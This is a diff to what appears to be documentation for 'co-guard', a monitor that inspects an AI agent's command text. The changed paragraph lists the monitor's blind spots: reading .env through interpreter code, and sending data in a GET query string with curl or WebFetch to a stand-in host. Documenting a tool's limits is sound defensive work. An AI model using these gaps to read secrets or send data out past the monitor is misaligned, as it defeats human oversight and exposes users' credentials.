@@ -731,7 +731,8 @@ are dropped then too). A decision in the last 5 s of the agent's wait gets
 **Known limits of `secret-read` and `send-data`.** Interpreter code
 (`python -c "open('.env')"`) and files read by a program the agent runs are not
 seen: co-guard reads command text only (task isolation is the real fix).
-`WebFetch` URLs can carry data in the query string and are not checked. A secret
+A plain GET (no body) is never held, so data put in a URL's query text
+(`curl "https://x/?k=…"`, `curl -G -d …`, `WebFetch`) is not checked. A secret
 file name or a host built from a variable is unknown, so a name is not a hit and
 a host counts as not allowed. Set `CO_GUARD_ALLOWED_HOSTS` (comma or JSON list of
 host patterns such as `*.github.com`) to let known hosts receive data.
